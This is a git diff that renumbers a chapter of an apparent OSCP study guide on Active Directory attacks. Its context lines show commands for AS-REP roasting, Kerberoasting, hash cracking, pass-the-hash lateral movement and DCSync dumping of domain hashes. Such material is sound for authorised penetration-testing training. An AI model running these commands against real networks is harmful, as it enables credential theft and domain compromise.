@@ -1,4 +1,4 @@
-# 14 — Active Directory Attacks — OSCP Scope
+# 13 — Active Directory Attacks — OSCP Scope
 
 [← Back to index](README.md)
 
@@ -10,7 +10,7 @@ typically involves: foothold on a workstation → lateral movement within AD →
 controller compromise. Practice AS-REP roasting, Kerberoasting, Pass-the-Hash, and
 BloodHound analysis.
 
-## 14.1 Initial AD Enumeration
+## 13.1 Initial AD Enumeration
 
 ```bash
 # From Kali with credentials
@@ -33,7 +33,7 @@ Get-DomainComputer -Unconstrained
 Find-LocalAdminAccess
 ```
 
-## 14.2 AS-REP Roasting
+## 13.2 AS-REP Roasting
 
 ```bash
 # Find accounts with pre-auth disabled (no creds needed)
@@ -53,7 +53,7 @@ impacket-GetNPUsers domain.local/user:pass -dc-ip DC_IP -request
 hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt
 ```
 
-## 14.3 Kerberoasting
+## 13.3 Kerberoasting
 
 ```bash
 # From Kali
@@ -75,7 +75,7 @@ Invoke-Kerberoast -OutputFormat Hashcat | Select-Object -ExpandProperty Hash
 hashcat -m 13100 kerb.hash /usr/share/wordlists/rockyou.txt
 ```
 
-## 14.4 Pass-the-Hash & Lateral Movement
+## 13.4 Pass-the-Hash & Lateral Movement
 
 ```bash
 # crackmapexec PtH
@@ -95,7 +95,7 @@ export KRB5CCNAME=user.ccache
 impacket-psexec -k -no-pass domain.local/user@TARGET
 ```
 
-## 14.5 DCSync & Domain Compromise
+## 13.5 DCSync & Domain Compromise
 
 ```bash
 # DCSync — dump all domain hashes (requires DA or Replication rights)
@@ -122,4 +122,4 @@ impacket-psexec domain/Administrator@DC_IP -hashes ':NTLM_HASH'
 
 ---
 
-[← Prev: 13 — Password Attacks](13-password-attacks.md) | [Next: 15 — Pivoting & Port Redirection →](15-pivoting-and-port-redirection.md)
+[← Prev: 12 — Password Attacks](13-password-attacks.md) | [Next: 14 — Pivoting & Port Redirection →](15-pivoting-and-port-redirection.md)
